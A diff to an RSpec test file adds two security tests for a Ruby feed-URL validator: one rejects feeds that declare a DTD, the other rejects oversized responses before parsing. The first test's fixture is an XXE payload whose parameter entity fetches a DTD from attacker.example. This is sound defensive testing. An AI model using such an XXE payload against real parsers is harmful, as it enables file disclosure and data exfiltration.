@@ -57,6 +57,19 @@ RSpec.describe Feeds::ValidateUrl, :vcr, type: :service do
     expect(described_class.call(valid_feed_url)).to be(true)
   end
 
+  it "returns false for a feed that declares a DTD" do
+    xxe_feed = <<~XML
+      <?xml version="1.0"?>
+      <!DOCTYPE rss [<!ENTITY % remote SYSTEM "http://attacker.example/evil.dtd"> %remote;]>
+      <rss version="2.0"><channel><title>t</title><item><title>i</title></item></channel></rss>
+    XML
+    stub_request(:get, test_url).to_return(status: 200, body: xxe_feed)
+    allow(Feedjira).to receive(:parse).and_call_original
+
+    expect(described_class.call(test_url)).to be(false)
+    expect(Feedjira).not_to have_received(:parse)
+  end
+
   describe "HTTP error status handling across locales" do
     %i[en fr pt].each do |locale|
       context "with #{locale} locale" do
@@ -147,6 +160,17 @@ RSpec.describe Feeds::ValidateUrl, :vcr, type: :service do
 
       expect { described_class.call(test_url) }.to raise_error(StandardError)
       expect(Rails.logger).to have_received(:warn).with(a_string_including("Feeds::ValidateUrl network error"))
+    end
+  end
+
+  describe "response size limit" do
+    it "returns false without invoking Feeds::ParseXml when the response exceeds MAX_XML_SIZE" do
+      allow(Feeds::ParseXml).to receive(:call)
+      oversized_body = "a" * (Feeds::Import::MAX_XML_SIZE + 1)
+      stub_request(:get, test_url).to_return(status: 200, body: oversized_body)
+
+      expect(described_class.call(test_url)).to be(false)
+      expect(Feeds::ParseXml).not_to have_received(:call)
     end
   end
 end
